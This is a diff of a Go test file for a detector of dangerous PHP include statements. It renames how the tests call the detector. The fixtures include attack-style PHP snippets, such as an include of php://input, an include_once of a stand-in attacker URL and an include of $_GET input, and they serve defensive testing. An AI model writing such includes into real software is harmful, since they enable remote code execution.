@@ -25,7 +25,7 @@ class Plugin {
         }
     }
 }`
-	if hasDangerousInclude(code) {
+	if phpExpressionsIn(code).hasDangerousInclude() {
 		t.Fatal("a method named include() whose body touches request input was reported as an include of request input")
 	}
 }
@@ -42,7 +42,7 @@ class A {
         return $x;
     }
 }`
-	if hasDangerousInclude(code) {
+	if phpExpressionsIn(code).hasDangerousInclude() {
 		t.Fatal("a function/method named require() was reported as an include of request input")
 	}
 }
@@ -60,7 +60,7 @@ func TestDangerousIncludeStillCatchesRealIncludes(t *testing.T) {
 		"php input":         `<?php include("php://input");`,
 		"remote wrapper":    `<?php include_once 'http://evil.example/x.txt';`,
 	} {
-		if !hasDangerousInclude(code) {
+		if !phpExpressionsIn(code).hasDangerousInclude() {
 			t.Errorf("%s: real dangerous include was not detected", name)
 		}
 	}
@@ -77,11 +77,11 @@ func TestDangerousIncludeDeclarationSeparators(t *testing.T) {
 		t.Run(name, func(t *testing.T) {
 			for _, keyword := range includeKeywords {
 				code := "<?php class A { function" + separator + keyword + "() { return $_GET['p']; } }"
-				if hasDangerousInclude(stripPHPCommentsFromCode(code)) {
+				if phpExpressionsIn(stripPHPCommentsFromCode(code)).hasDangerousInclude() {
 					t.Fatalf("method declaration %q was treated as an include", keyword)
 				}
 				code = "<?php class A { function" + separator + keyword + "() { include $_GET['p']; } }"
-				if !hasDangerousInclude(stripPHPCommentsFromCode(code)) {
+				if !phpExpressionsIn(stripPHPCommentsFromCode(code)).hasDangerousInclude() {
 					t.Fatalf("real include inside method %q was missed", keyword)
 				}
 			}
@@ -100,7 +100,7 @@ func TestDangerousIncludeScalesLinearlyWithWhitespace(t *testing.T) {
 	measure := func(spaces int) time.Duration {
 		code := "<?php class A { function" + strings.Repeat(" ", spaces) + "include() { return $_GET['p']; } }"
 		start := time.Now()
-		if hasDangerousInclude(code) {
+		if phpExpressionsIn(code).hasDangerousInclude() {
 			t.Fatal("long declaration was treated as an include")
 		}
 		return time.Since(start)
